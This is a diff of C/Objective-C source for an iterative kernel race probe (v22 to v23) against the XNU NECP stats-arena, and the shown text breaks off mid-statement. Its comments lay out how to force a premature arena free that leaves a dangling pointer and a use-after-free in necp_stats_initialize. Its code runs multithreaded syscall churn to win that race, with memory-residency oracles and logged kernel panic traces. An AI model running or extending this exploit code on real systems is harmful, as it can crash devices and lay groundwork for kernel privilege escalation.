@@ -185,41 +185,26 @@ void ProbeVNLink(void) {
     [[ProbeLog shared] log:@"vnlink: capability done"];
 }
 
-// ---- risky v22 probe: NECP stats-arena race - callout fire with L=0 (stored=1, D=1) => silent premature free leaves dangling stats_arena_active ----
+// ---- risky v23 probe: NECP stats-arena race - repeat probe22 (remove ALL flows, L=0) over 6 attempts to land D=1 silent free + dangling stats_arena_active ----
 //
-// probe21 B1 (2.3s churn, 16:32) armed the 10s idle callout, trimmed the 6
-// adders and waited.  Panic at 16:32:29.508 (trim+~11s = callout fire):
-//   skmem_cache_destroy: 'skc.kstats.stats-0.LiveContainer.772' not empty
-//   (64 unfreed) @skmem_cache.c:856
-//   stack: skmem_cache_destroy <- skmem_arena_destroy <- necp_arena_info_free
-//          <- necp_stats_arenas_destroy <- necp_close_empty_arenas_callout
-//   (kernel_task thread_call worker, pid 0)
-// That is a D=1 hit: the 6th trim REMOVE check saw use_count==3, re-armed the
-// callout and left stored=2 with the anchor flow alive (1 kstats object in a
-// 64-chunk slab => sl_bufinuse==64).  At fire destroy(FALSE) released fd_data
-// ref (2->1), active=NULL, then removed the arena from the list and released
-// 1->0 -> necp_arena_info_free; only the skmem_cache_destroy "not empty"
-// assertion stopped the arena from being freed while the anchor flow lived.
-//
-// probe22 avoids that guard: remove ALL flows (6 adders + anchor, L=0) before
-// the callout fires.
-//   D=0: last REMOVE check sees 3 (arms), after final release stored=2.
-//        Fire: active==2 -> release (2->1), active=NULL; list count==1 ->
-//        remove + release 1->0 -> necp_arena_info_free with empty caches
-//        (normal idle reap, clean).
-//   D=1: the 6th REMOVE check sees 3 (arms), after 6 releases stored=2,L=1;
-//        7th (anchor client) check sees 2, release -> stored=1,L=0.
-//        Fire: active check (==2) is skipped because stored==1, so
-//        stats_arena_active is NOT cleared; list count==1 -> remove + release
-//        1->0 -> necp_arena_info_free succeeds (L=0 -> skmem caches empty) and
-//        zfrees nai while fd_data->stats_arena_active still points to it!
-//        => silent premature free + dangling stats_arena_active (live fd).
-//        V1 ADD_FLOW(stats) then skips necp_arena_initialize (active != NULL)
-//        and necp_stats_initialize / necp_arena_stats_obj_alloc dereference
-//        the freed nai (+0x18 nai_arena etc.) -> UAF panic/use.
-//   D>=2: stored hits 0 while attached during the removals -> chain VERIFY
-//        panic in necp_client_remove (fast fail).
-// Attempts 2.1 / 2.3 / 2.5s (fresh fd each); only clean closes continue.
+// probe22 ran 3 attempts (2.1/2.3/2.5s) cleanly: each removed 7 flows (6 adders
+// + anchor, L=0), waited 12s, then V1 ADD_FLOW(stats) returned r=0 with a
+// mapped uaddr and close was clean.  That is the D<=0 signature, meaning none
+// of the 3 attempts rolled D=1 (D=1 should make the 6th REMOVE re-arm the
+// callout while stored=2, the 7th leave stored=1,L=0, fire skip the active==2
+// branch -> dangling stats_arena_active -> V1 necp_stats_initialize UAF).
+// probe21 B1 had shown the same 2.3s recipe rolling D=1 once, so the event is
+// stochastic (~1 per several attempts).  probe23 keeps the exact probe22 state
+// machine and runs 6 attempts: durations 2.2 / 2.4 / 2.0 / 2.6 / 2.3 / 2.5s
+// (fresh fd each; after L=0 and 12s wait, V1 adds a client + stats flow:
+//   D=0  -> callout active==2 branch sets active=NULL, frees cleanly; V1
+//           creates a new arena, close clean.
+//   D=1  -> callout active!=2 branch skipped, list loop frees arena (L=0 so
+//           skmem caches empty); stats_arena_active left dangling; V1
+//           ADD_FLOW(stats) skips arena create and dereferences freed nai in
+//           necp_stats_initialize/necp_arena_stats_obj_alloc -> UAF.
+//   D>=2 -> stored reaches 0 while attached during removals -> chain VERIFY in
+//           necp_client_remove.)
 // Phase A = capability + vec oracle baseline.
 
 #include <sys/mman.h>
@@ -230,14 +215,14 @@ void ProbeVNLink(void) {
 #define SYS_NECP_OPEN 501
 #define SYS_NECP_CLIENT_ACTION 502
 
-#define P22_STATS_SIZE 168u
-#define P22_CCLIENT_FLOWS 4
-#define P22_BURST_FLOWS 64
-#define P22_ADDER_WORKERS 6
-#define P22_BALL_CLIENTS 64
-#define P22_BALL_FLOWS 6
+#define P23_STATS_SIZE 168u
+#define P23_CCLIENT_FLOWS 4
+#define P23_BURST_FLOWS 64
+#define P23_ADDER_WORKERS 6
+#define P23_BALL_CLIENTS 64
+#define P23_BALL_FLOWS 6
 
-struct p22_warg {
+struct p23_warg {
     int kind;
     int idx;
     int fd;
@@ -245,27 +230,27 @@ struct p22_warg {
     uint8_t regid[16];
 };
 
-static atomic_int g_p22_stop;
-static atomic_long g_p22_add_client_ok, g_p22_add_client_err;
-static atomic_long g_p22_add_flow_ok, g_p22_add_flow_stats, g_p22_add_flow_err;
-static atomic_long g_p22_rm_flow_ok, g_p22_rm_flow_err;
-static atomic_long g_p22_rm_client_ok, g_p22_rm_client_err;
-static atomic_long g_p22_cycles, g_p22_sched_calls, g_p22_bogus_ok, g_p22_sched_other;
-static atomic_long g_p22_burst_cycles, g_p22_burst_add_ok, g_p22_burst_add_stats, g_p22_burst_add_err, g_p22_burst_rm_ok, g_p22_burst_rm_err;
-static atomic_long g_p22_ball_client_ok, g_p22_ball_client_err, g_p22_ball_flow_ok, g_p22_ball_flow_err;
+static atomic_int g_p23_stop;
+static atomic_long g_p23_add_client_ok, g_p23_add_client_err;
+static atomic_long g_p23_add_flow_ok, g_p23_add_flow_stats, g_p23_add_flow_err;
+static atomic_long g_p23_rm_flow_ok, g_p23_rm_flow_err;
+static atomic_long g_p23_rm_client_ok, g_p23_rm_client_err;
+static atomic_long g_p23_cycles, g_p23_sched_calls, g_p23_bogus_ok, g_p23_sched_other;
+static atomic_long g_p23_burst_cycles, g_p23_burst_add_ok, g_p23_burst_add_stats, g_p23_burst_add_err, g_p23_burst_rm_ok, g_p23_burst_rm_err;
+static atomic_long g_p23_ball_client_ok, g_p23_ball_client_err, g_p23_ball_flow_ok, g_p23_ball_flow_err;
 
-static int p22_uuid_nonzero(const uint8_t *p) {
+static int p23_uuid_nonzero(const uint8_t *p) {
     for (int i = 0; i < 16; i++) {
         if (p[i]) return 1;
     }
     return 0;
 }
 
-static int p22_uuid_equal(const uint8_t *a, const uint8_t *b) {
+static int p23_uuid_equal(const uint8_t *a, const uint8_t *b) {
     return memcmp(a, b, 16) == 0;
 }
 
-static long p22_add_client(int fd, uint8_t *cid) {
+static long p23_add_client(int fd, uint8_t *cid) {
     memset(cid, 0, 16);
     uint8_t params[9];
     params[0] = 250;                 // NECP_CLIENT_PARAMETER_FLAGS
@@ -277,13 +262,13 @@ static long p22_add_client(int fd, uint8_t *cid) {
     return syscall(SYS_NECP_CLIENT_ACTION, fd, 1, cid, (size_t)16, params, (size_t)9);
 }
 
-static long p22_add_flow(int fd, const uint8_t *cid, uint8_t *buf) {
+static long p23_add_flow(int fd, const uint8_t *cid, uint8_t *buf) {
     memset(buf, 0, 60);
     uint16_t flags = 0;
     uint16_t sc = 1;
     memcpy(buf + 32, &flags, 2);
     memcpy(buf + 34, &sc, 2);
-    uint32_t st = 1, sv = 1, ss = P22_STATS_SIZE;   // TCP, ver 1, size 168
+    uint32_t st = 1, sv = 1, ss = P23_STATS_SIZE;   // TCP, ver 1, size 168
     memcpy(buf + 36, &st, 4);
     memcpy(buf + 40, &sv, 4);
     memcpy(buf + 44, &ss, 4);
@@ -291,17 +276,17 @@ static long p22_add_flow(int fd, const uint8_t *cid, uint8_t *buf) {
     return syscall(SYS_NECP_CLIENT_ACTION, fd, 17, cid, (size_t)16, buf, (size_t)60);
 }
 
-static long p22_remove_flow(int fd, const uint8_t *regid) {
+static long p23_remove_flow(int fd, const uint8_t *regid) {
     errno = 0;
     return syscall(SYS_NECP_CLIENT_ACTION, fd, 18, regid, (size_t)16, NULL, (size_t)0);
 }
 
-static long p22_remove_client(int fd, const uint8_t *cid) {
+static long p23_remove_client(int fd, const uint8_t *cid) {
     errno = 0;
     return syscall(SYS_NECP_CLIENT_ACTION, fd, 2, cid, (size_t)16, NULL, (size_t)0);
 }
 
-static long p22_remove_bogus(int fd) {
+static long p23_remove_bogus(int fd) {
     static const uint8_t bogus[16] = {
         0xde, 0xad, 0xbe, 0xef, 0x11, 0x22, 0x33, 0x44,
         0x55, 0x66, 0x77, 0x88, 0x99, 0xaa, 0xbb, 0xcc
@@ -310,118 +295,118 @@ static long p22_remove_bogus(int fd) {
     return syscall(SYS_NECP_CLIENT_ACTION, fd, 2, bogus, (size_t)16, NULL, (size_t)0);
 }
 
-static void *p22_worker(void *arg) {
-    struct p22_warg *wa = (struct p22_warg *)arg;
+static void *p23_worker(void *arg) {
+    struct p23_warg *wa = (struct p23_warg *)arg;
     int fd = wa->fd;
 
     if (wa->kind == 0) {
         // client-cycle: ADD client, 4 stats flows, REMOVE client
-        while (!atomic_load(&g_p22_stop)) {
+        while (!atomic_load(&g_p23_stop)) {
             uint8_t cid[16];
-            long r = p22_add_client(fd, cid);
+            long r = p23_add_client(fd, cid);
             int e = errno;
             if (r != 0) {
-                atomic_fetch_add(&g_p22_add_client_err, 1);
+                atomic_fetch_add(&g_p23_add_client_err, 1);
                 if (e == ENOENT || e == EINVAL || e == EBADF) usleep(20);
                 continue;
             }
-            atomic_fetch_add(&g_p22_add_client_ok, 1);
-            for (int k = 0; k < P22_CCLIENT_FLOWS; k++) {
+            atomic_fetch_add(&g_p23_add_client_ok, 1);
+            for (int k = 0; k < P23_CCLIENT_FLOWS; k++) {
                 uint8_t buf[60];
-                long fr = p22_add_flow(fd, cid, buf);
+                long fr = p23_add_flow(fd, cid, buf);
                 if (fr == 0) {
-                    atomic_fetch_add(&g_p22_add_flow_ok, 1);
+                    atomic_fetch_add(&g_p23_add_flow_ok, 1);
                     uint64_t su = 0;
                     memcpy(&su, buf + 52, 8);
-                    if (su) atomic_fetch_add(&g_p22_add_flow_stats, 1);
+                    if (su) atomic_fetch_add(&g_p23_add_flow_stats, 1);
                 } else {
-                    atomic_fetch_add(&g_p22_add_flow_err, 1);
+                    atomic_fetch_add(&g_p23_add_flow_err, 1);
                     break;
                 }
             }
-            long rr = p22_remove_client(fd, cid);
-            if (rr == 0) atomic_fetch_add(&g_p22_rm_client_ok, 1);
-            else atomic_fetch_add(&g_p22_rm_client_err, 1);
-            atomic_fetch_add(&g_p22_cycles, 1);
+            long rr = p23_remove_client(fd, cid);
+            if (rr == 0) atomic_fetch_add(&g_p23_rm_client_ok, 1);
+            else atomic_fetch_add(&g_p23_rm_client_err, 1);
+            atomic_fetch_add(&g_p23_cycles, 1);
         }
     } else if (wa->kind == 1) {
         // flow-cycle on persistent client: REMOVE_FLOW, ADD_FLOW(+stats)
-        int have = p22_uuid_nonzero(wa->regid);
-        while (!atomic_load(&g_p22_stop)) {
+        int have = p23_uuid_nonzero(wa->regid);
+        while (!atomic_load(&g_p23_stop)) {
             if (have) {
-                long rr = p22_remove_flow(fd, wa->regid);
+                long rr = p23_remove_flow(fd, wa->regid);
                 int re = errno;
                 if (rr == 0) {
-                    atomic_fetch_add(&g_p22_rm_flow_ok, 1);
+                    atomic_fetch_add(&g_p23_rm_flow_ok, 1);
                     have = 0;
                 } else {
-                    atomic_fetch_add(&g_p22_rm_flow_err, 1);
+                    atomic_fetch_add(&g_p23_rm_flow_err, 1);
                     if (re == ENOENT) have = 0;
                     else { usleep(20); continue; }
                 }
             }
             uint8_t buf[60];
-            long fr = p22_add_flow(fd, wa->cid, buf);
+            long fr = p23_add_flow(fd, wa->cid, buf);
             int fe = errno;
             if (fr == 0) {
-                atomic_fetch_add(&g_p22_add_flow_ok, 1);
+                atomic_fetch_add(&g_p23_add_flow_ok, 1);
                 uint64_t su = 0;
                 memcpy(&su, buf + 52, 8);
-                if (su) atomic_fetch_add(&g_p22_add_flow_stats, 1);
+                if (su) atomic_fetch_add(&g_p23_add_flow_stats, 1);
                 memcpy(wa->regid, buf + 16, 16);
-                have = p22_uuid_nonzero(wa->regid);
+                have = p23_uuid_nonzero(wa->regid);
             } else {
-                atomic_fetch_add(&g_p22_add_flow_err, 1);
+                atomic_fetch_add(&g_p23_add_flow_err, 1);
                 if (fe == ENOENT || fe == EINVAL) usleep(30);
             }
-            atomic_fetch_add(&g_p22_cycles, 1);
+            atomic_fetch_add(&g_p23_cycles, 1);
         }
     } else {
         // scheduler: bogus REMOVE to hit the use_count==3 idle check
-        while (!atomic_load(&g_p22_stop)) {
-            long r = p22_remove_bogus(fd);
+        while (!atomic_load(&g_p23_stop)) {
+            long r = p23_remove_bogus(fd);
             int e = errno;
-            atomic_fetch_add(&g_p22_sched_calls, 1);
-            if (r == 0) atomic_fetch_add(&g_p22_bogus_ok, 1);
-            else if (e != ENOENT) atomic_fetch_add(&g_p22_sched_other, 1);
+            atomic_fetch_add(&g_p23_sched_calls, 1);
+            if (r == 0) atomic_fetch_add(&g_p23_bogus_ok, 1);
+            else if (e != ENOENT) atomic_fetch_add(&g_p23_sched_other, 1);
         }
     }
     return NULL;
 }
 
-static void *p22_burst_worker(void *arg) {
+static void *p23_burst_worker(void *arg) {
     int fd = (int)(intptr_t)arg;
-    while (!atomic_load(&g_p22_stop)) {
+    while (!atomic_load(&g_p23_stop)) {
         uint8_t cid[16];
         memset(cid, 0, 16);
-        long r = p22_add_client(fd, cid);
-        if (r != 0 || !p22_uuid_nonzero(cid)) {
-            atomic_fetch_add(&g_p22_burst_add_err, 1);
+        long r = p23_add_client(fd, cid);
+        if (r != 0 || !p23_uuid_nonzero(cid)) {
+            atomic_fetch_add(&g_p23_burst_add_err, 1);
             usleep(20);
             continue;
         }
-        for (int k = 0; k < P22_BURST_FLOWS; k++) {
+        for (int k = 0; k < P23_BURST_FLOWS; k++) {
             uint8_t buf[60];
-            long fr = p22_add_flow(fd, cid, buf);
+            long fr = p23_add_flow(fd, cid, buf);
             if (fr == 0) {
-                atomic_fetch_add(&g_p22_burst_add_ok, 1);
+                atomic_fetch_add(&g_p23_burst_add_ok, 1);
                 uint64_t su = 0;
                 memcpy(&su, buf + 52, 8);
-                if (su) atomic_fetch_add(&g_p22_burst_add_stats, 1);
+                if (su) atomic_fetch_add(&g_p23_burst_add_stats, 1);
             } else {
-                atomic_fetch_add(&g_p22_burst_add_err, 1);
+                atomic_fetch_add(&g_p23_burst_add_err, 1);
                 break;
             }
         }
-        long rr = p22_remove_client(fd, cid);
-        if (rr == 0) atomic_fetch_add(&g_p22_burst_rm_ok, 1);
-        else atomic_fetch_add(&g_p22_burst_rm_err, 1);
-        atomic_fetch_add(&g_p22_burst_cycles, 1);
+        long rr = p23_remove_client(fd, cid);
+        if (rr == 0) atomic_fetch_add(&g_p23_burst_rm_ok, 1);
+        else atomic_fetch_add(&g_p23_burst_rm_err, 1);
+        atomic_fetch_add(&g_p23_burst_cycles, 1);
     }
     return NULL;
 }
 
-static int p22_mapping_vec(uint64_t uaddr) {
+static int p23_mapping_vec(uint64_t uaddr) {
     if (uaddr == 0) return -2;
     unsigned char vec[1] = { 0xFF };
     errno = 0;
@@ -430,12 +415,12 @@ static int p22_mapping_vec(uint64_t uaddr) {
     return (int)vec[0];   // bit0 = MINCORE_INCORE (page resident)
 }
 
-static int p22_mapping_present(uint64_t uaddr) {
-    int v = p22_mapping_vec(uaddr);
+static int p23_mapping_present(uint64_t uaddr) {
+    int v = p23_mapping_vec(uaddr);
     return (v >= 0 && (v & 1)) ? 1 : 0;
 }
 
-static int p22_safe_read(uint64_t uaddr) {
+static int p23_safe_read(uint64_t uaddr) {
     if (uaddr == 0) return -999;
     uint8_t b = 0;
     vm_size_t out = 0;
@@ -446,64 +431,64 @@ static int p22_safe_read(uint64_t uaddr) {
     return -(int)kr;
 }
 
-static void p22_reset_counters(void) {
-    atomic_store(&g_p22_add_client_ok, 0);
-    atomic_store(&g_p22_add_client_err, 0);
-    atomic_store(&g_p22_add_flow_ok, 0);
-    atomic_store(&g_p22_add_flow_stats, 0);
-    atomic_store(&g_p22_add_flow_err, 0);
-    atomic_store(&g_p22_rm_flow_ok, 0);
-    atomic_store(&g_p22_rm_flow_err, 0);
-    atomic_store(&g_p22_rm_client_ok, 0);
-    atomic_store(&g_p22_rm_client_err, 0);
-    atomic_store(&g_p22_cycles, 0);
-    atomic_store(&g_p22_sched_calls, 0);
-    atomic_store(&g_p22_bogus_ok, 0);
-    atomic_store(&g_p22_sched_other, 0);
-    atomic_store(&g_p22_burst_cycles, 0);
-    atomic_store(&g_p22_burst_add_ok, 0);
-    atomic_store(&g_p22_burst_add_stats, 0);
-    atomic_store(&g_p22_burst_add_err, 0);
-    atomic_store(&g_p22_burst_rm_ok, 0);
-    atomic_store(&g_p22_burst_rm_err, 0);
-    atomic_store(&g_p22_ball_client_ok, 0);
-    atomic_store(&g_p22_ball_client_err, 0);
-    atomic_store(&g_p22_ball_flow_ok, 0);
-    atomic_store(&g_p22_ball_flow_err, 0);
+static void p23_reset_counters(void) {
+    atomic_store(&g_p23_add_client_ok, 0);
+    atomic_store(&g_p23_add_client_err, 0);
+    atomic_store(&g_p23_add_flow_ok, 0);
+    atomic_store(&g_p23_add_flow_stats, 0);
+    atomic_store(&g_p23_add_flow_err, 0);
+    atomic_store(&g_p23_rm_flow_ok, 0);
+    atomic_store(&g_p23_rm_flow_err, 0);
+    atomic_store(&g_p23_rm_client_ok, 0);
+    atomic_store(&g_p23_rm_client_err, 0);
+    atomic_store(&g_p23_cycles, 0);
+    atomic_store(&g_p23_sched_calls, 0);
+    atomic_store(&g_p23_bogus_ok, 0);
+    atomic_store(&g_p23_sched_other, 0);
+    atomic_store(&g_p23_burst_cycles, 0);
+    atomic_store(&g_p23_burst_add_ok, 0);
+    atomic_store(&g_p23_burst_add_stats, 0);
+    atomic_store(&g_p23_burst_add_err, 0);
+    atomic_store(&g_p23_burst_rm_ok, 0);
+    atomic_store(&g_p23_burst_rm_err, 0);
+    atomic_store(&g_p23_ball_client_ok, 0);
+    atomic_store(&g_p23_ball_client_err, 0);
+    atomic_store(&g_p23_ball_flow_ok, 0);
+    atomic_store(&g_p23_ball_flow_err, 0);
 }
 
 void ProbeVNLinkRace(void) {
-    [[ProbeLog shared] log:@"probe22: start (v22) NECP stats-arena race: arm idle callout -> churn -> remove ALL flows (L=0) -> D=1 silent free leaves dangling stats_arena_active"];
+    [[ProbeLog shared] log:@"probe23: start (v23) NECP stats-arena race: 6 attempts L=0 remove-all -> D=1 callout silent free leaves dangling stats_arena_active"];
 
     // ================= Phase A: capability + mincore vec oracle baseline =================
     {
         errno = 0;
         long fd = syscall(SYS_NECP_OPEN, 0);
         int e = errno;
-        [[ProbeLog shared] log:@"probe22: A necp_open(0) -> fd=%ld errno=%d", fd, e];
+        [[ProbeLog shared] log:@"probe23: A necp_open(0) -> fd=%ld errno=%d", fd, e];
         if (fd >= 0) {
             uint8_t c1[16], c2[16];
             uint64_t su1 = 0;
             memset(c1, 0, 16);
             memset(c2, 0, 16);
-            long r1 = p22_add_client((int)fd, c1);
+            long r1 = p23_add_client((int)fd, c1);
             int e1 = errno;
-            long r2 = p22_add_client((int)fd, c2);
+            long r2 = p23_add_client((int)fd, c2);
             int e2 = errno;
-            [[ProbeLog shared] log:@"probe22: A ADD c1 r=%ld e=%d nz=%d ; ADD c2 r=%ld e=%d nz=%d distinct=%d",
-                r1, e1, p22_uuid_nonzero(c1), r2, e2, p22_uuid_nonzero(c2), !p22_uuid_equal(c1, c2)];
+            [[ProbeLog shared] log:@"probe23: A ADD c1 r=%ld e=%d nz=%d ; ADD c2 r=%ld e=%d nz=%d distinct=%d",
+                r1, e1, p23_uuid_nonzero(c1), r2, e2, p23_uuid_nonzero(c2), !p23_uuid_equal(c1, c2)];
             if (r1 == 0 && r2 == 0) {
                 uint8_t b1[60], b2[60];
-                long f1 = p22_add_flow((int)fd, c1, b1);
+                long f1 = p23_add_flow((int)fd, c1, b1);
                 int fe1 = errno;
                 uint64_t su2 = 0;
                 memcpy(&su1, b1 + 52, 8);
-                long f2 = p22_add_flow((int)fd, c2, b2);
+                long f2 = p23_add_flow((int)fd, c2, b2);
                 int fe2 = errno;
                 memcpy(&su2, b2 + 52, 8);
-                [[ProbeLog shared] log:@"probe22: A ADD_FLOW c1 r=%ld e=%d reg=%d stats=%d ; c2 r=%ld e=%d reg=%d stats=%d",
-                    f1, fe1, p22_uuid_nonzero(b1 + 16), su1 != 0,
-                    f2, fe2, p22_uuid_nonzero(b2 + 16), su2 != 0];
+                [[ProbeLog shared] log:@"probe23: A ADD_FLOW c1 r=%ld e=%d reg=%d stats=%d ; c2 r=%ld e=%d reg=%d stats=%d",
+                    f1, fe1, p23_uuid_nonzero(b1 + 16), su1 != 0,
+                    f2, fe2, p23_uuid_nonzero(b2 + 16), su2 != 0];
                 if (su1) {
                     volatile uint8_t t1 = *(volatile uint8_t *)(uintptr_t)su1;
                     (void)t1;
@@ -512,44 +497,44 @@ void ProbeVNLinkRace(void) {
                     volatile uint8_t t2 = *(volatile uint8_t *)(uintptr_t)su2;
                     (void)t2;
                 }
-                [[ProbeLog shared] log:@"probe22: A pre vec su1=%d su2=%d mapped=%d/%d (vec bit0=1 while arena alive)",
-                    p22_mapping_vec(su1), p22_mapping_vec(su2),
-                    p22_mapping_present(su1), p22_mapping_present(su2)];
-                if (f1 == 0 && p22_uuid_nonzero(b1 + 16)) {
-                    long rr = p22_remove_flow((int)fd, b1 + 16);
+                [[ProbeLog shared] log:@"probe23: A pre vec su1=%d su2=%d mapped=%d/%d (vec bit0=1 while arena alive)",
+                    p23_mapping_vec(su1), p23_mapping_vec(su2),
+                    p23_mapping_present(su1), p23_mapping_present(su2)];
+                if (f1 == 0 && p23_uuid_nonzero(b1 + 16)) {
+                    long rr = p23_remove_flow((int)fd, b1 + 16);
                     int re = errno;
-                    [[ProbeLog shared] log:@"probe22: A REMOVE_FLOW c1 r=%ld e=%d", rr, re];
+                    [[ProbeLog shared] log:@"probe23: A REMOVE_FLOW c1 r=%ld e=%d", rr, re];
                 }
-                if (f2 == 0 && p22_uuid_nonzero(b2 + 16)) {
-                    long rr = p22_remove_flow((int)fd, b2 + 16);
+                if (f2 == 0 && p23_uuid_nonzero(b2 + 16)) {
+                    long rr = p23_remove_flow((int)fd, b2 + 16);
                     int re = errno;
-                    [[ProbeLog shared] log:@"probe22: A REMOVE_FLOW c2 r=%ld e=%d", rr, re];
+                    [[ProbeLog shared] log:@"probe23: A REMOVE_FLOW c2 r=%ld e=%d", rr, re];
                 }
-                long rc1 = p22_remove_client((int)fd, c1);
+                long rc1 = p23_remove_client((int)fd, c1);
                 int ec1 = errno;
-                long rc2 = p22_remove_client((int)fd, c2);
+                long rc2 = p23_remove_client((int)fd, c2);
                 int ec2 = errno;
-                [[ProbeLog shared] log:@"probe22: A REMOVE c1 r=%ld e=%d ; REMOVE c2 r=%ld e=%d", rc1, ec1, rc2, ec2];
+                [[ProbeLog shared] log:@"probe23: A REMOVE c1 r=%ld e=%d ; REMOVE c2 r=%ld e=%d", rc1, ec1, rc2, ec2];
             }
             close((int)fd);
-            [[ProbeLog shared] log:@"probe22: A post close vec su1=%d mapped=%d (expect vec bit0=0 unmapped if nai freed; bit0=1 => leak)",
-                p22_mapping_vec(su1), p22_mapping_present(su1)];
+            [[ProbeLog shared] log:@"probe23: A post close vec su1=%d mapped=%d (expect vec bit0=0 unmapped if nai freed; bit0=1 => leak)",
+                p23_mapping_vec(su1), p23_mapping_present(su1)];
         }
     }
 
     // ================= Phase B: arm idle callout -> churn -> trim -> wait fire -> UAF probes =================
     {
-        const double durs[] = { 2.1, 2.3, 2.5 };
+        const double durs[] = { 2.2, 2.4, 2.0, 2.6, 2.3, 2.5 };
         const int natt = (int)(sizeof(durs) / sizeof(durs[0]));
         for (int attempt = 0; attempt < natt; attempt++) {
             const double dur = durs[attempt];
-            atomic_store(&g_p22_stop, 0);
-            p22_reset_counters();
+            atomic_store(&g_p23_stop, 0);
+            p23_reset_counters();
 
             errno = 0;
             int fd = (int)syscall(SYS_NECP_OPEN, 0);
             if (fd < 0) {
-                [[ProbeLog shared] log:@"probe22: B%d necp_open failed errno=%d", attempt, errno];
+                [[ProbeLog shared] log:@"probe23: B%d necp_open failed errno=%d", attempt, errno];
                 return;
             }
             double ta = vnl_now();
@@ -561,59 +546,59 @@ void ProbeVNLinkRace(void) {
             memset(acid, 0, 16);
             memset(abuf, 0, 60);
             memset(areg, 0, 16);
-            long ar = p22_add_client(fd, acid);
+            long ar = p23_add_client(fd, acid);
             int are = errno;
             long af = -1;
             int afe = 0;
             if (ar == 0) {
-                af = p22_add_flow(fd, acid, abuf);
+                af = p23_add_flow(fd, acid, abuf);
                 afe = errno;
                 if (af == 0) {
                     memcpy(areg, abuf + 16, 16);
                 }
             }
-            [[ProbeLog shared] log:@"probe22: B%d anchor add_client r=%ld e=%d add_flow r=%ld e=%d reg=%d t=%.3f",
-                attempt, ar, are, af, afe, p22_uuid_nonzero(areg), vnl_now() - ta];
+            [[ProbeLog shared] log:@"probe23: B%d anchor add_client r=%ld e=%d add_flow r=%ld e=%d reg=%d t=%.3f",
+                attempt, ar, are, af, afe, p23_uuid_nonzero(areg), vnl_now() - ta];
 
             // 2) arm delayed necp_close_empty_arenas_tcall: bogus REMOVE idle check sees use_count==3
-            long armr = p22_remove_bogus(fd);
+            long armr = p23_remove_bogus(fd);
             int arme = errno;
-            [[ProbeLog shared] log:@"probe22: B%d armed idle-check bogus REMOVE r=%ld e=%d t=%.3f (callout due ~+10-11s)",
+            [[ProbeLog shared] log:@"probe23: B%d armed idle-check bogus REMOVE r=%ld e=%d t=%.3f (callout due ~+10-11s)",
                 attempt, armr, arme, vnl_now() - ta];
 
             // 3) 6 adder clients each 1 stats flow -> L=7 flows, stored=9 at D=0
-            static struct p22_warg wargs[P22_ADDER_WORKERS];
+            static struct p23_warg wargs[P23_ADDER_WORKERS];
             memset(wargs, 0, sizeof(wargs));
             int pre_ok = 0;
-            for (int i = 0; i < P22_ADDER_WORKERS; i++) {
+            for (int i = 0; i < P23_ADDER_WORKERS; i++) {
                 wargs[i].kind = 1;
                 wargs[i].idx = i;
                 wargs[i].fd = fd;
                 uint8_t cid[16];
                 uint8_t buf[60];
                 memset(cid, 0, 16);
-                long r = p22_add_client(fd, cid);
-                if (r == 0 && p22_uuid_nonzero(cid)) {
+                long r = p23_add_client(fd, cid);
+                if (r == 0 && p23_uuid_nonzero(cid)) {
                     memcpy(wargs[i].cid, cid, 16);
-                    long f = p22_add_flow(fd, wargs[i].cid, buf);
+                    long f = p23_add_flow(fd, wargs[i].cid, buf);
                     if (f == 0) {
                         memcpy(wargs[i].regid, buf + 16, 16);
                         pre_ok++;
                     }
                 }
             }
-            [[ProbeLog shared] log:@"probe22: B%d adders_ready=%d anchor_ok=%d dur=%.1fs L0=%d stored0=%d t=%.3f",
+            [[ProbeLog shared] log:@"probe23: B%d adders_ready=%d anchor_ok=%d dur=%.1fs L0=%d stored0=%d t=%.3f",
                 attempt, pre_ok, (af == 0) ? 1 : 0, dur, pre_ok + ((af == 0) ? 1 : 0),
                 pre_ok + ((af == 0) ? 1 : 0) + 2, vnl_now() - ta];
 
-            pthread_t ath[P22_ADDER_WORKERS];
+            pthread_t ath[P23_ADDER_WORKERS];
             int astarted = 0;
-            for (int i = 0; i < P22_ADDER_WORKERS; i++) {
-                if (pthread_create(&ath[i], NULL, p22_worker, &wargs[i]) == 0) astarted++;
+            for (int i = 0; i < P23_ADDER_WORKERS; i++) {
+                if (pthread_create(&ath[i], NULL, p23_worker, &wargs[i]) == 0) astarted++;
             }
             pthread_t bth;
-            int bstarted = (pthread_create(&bth, NULL, p22_burst_worker, (void *)(intptr_t)fd) == 0);
-            [[ProbeLog shared] log:@"probe22: B%d started adders=%d burst=%d t=%.3f", attempt, astarted, bstarted, vnl_now() - ta];
+            int bstarted = (pthread_create(&bth, NULL, p23_burst_worker, (void *)(intptr_t)fd) == 0);
+            [[ProbeLog shared] log:@"probe23: B%d started adders=%d burst=%d t=%.3f", attempt, astarted, bstarted, vnl_now() - ta];
 
             double t0 = vnl_now();
             double tlast = t0;
@@ -622,51 +607,51 @@ void ProbeVNLinkRace(void) {
                 double tl = vnl_now();
                 if (tl - tlast >= 1.0 && (tl - t0) < (dur - 0.2)) {
                     tlast = tl;
-                    [[ProbeLog shared] log:@"probe22: B%d t=%.1f/%.1fs burst{cyc=%ld,add=%ld,rm=%ld,aerr=%ld,rerr=%ld} add{cyc=%ld,af=%ld,rf=%ld,err=%ld}",
+                    [[ProbeLog shared] log:@"probe23: B%d t=%.1f/%.1fs burst{cyc=%ld,add=%ld,rm=%ld,aerr=%ld,rerr=%ld} add{cyc=%ld,af=%ld,rf=%ld,err=%ld}",
                         attempt, tl - t0, dur,
-                        (long)atomic_load(&g_p22_burst_cycles), (long)atomic_load(&g_p22_burst_add_ok),
-                        (long)atomic_load(&g_p22_burst_rm_ok), (long)atomic_load(&g_p22_burst_add_err),
-                        (long)atomic_load(&g_p22_burst_rm_err),
-                        (long)atomic_load(&g_p22_cycles), (long)atomic_load(&g_p22_add_flow_ok),
-                        (long)atomic_load(&g_p22_rm_flow_ok), (long)atomic_load(&g_p22_add_flow_err)];
+                        (long)atomic_load(&g_p23_burst_cycles), (long)atomic_load(&g_p23_burst_add_ok),
+                        (long)atomic_load(&g_p23_burst_rm_ok), (long)atomic_load(&g_p23_burst_add_err),
+                        (long)atomic_load(&g_p23_burst_rm_err),
+                        (long)atomic_load(&g_p23_cycles), (long)atomic_load(&g_p23_add_flow_ok),
+                        (long)atomic_load(&g_p23_rm_flow_ok), (long)atomic_load(&g_p23_add_flow_err)];
                 }
             }
-            [[ProbeLog shared] log:@"probe22: B%d churn done, stopping burst{cyc=%ld,add=%ld,rm=%ld,aerr=%ld,rerr=%ld} add{cyc=%ld,af=%ld,rf=%ld,err=%ld} t=%.3f",
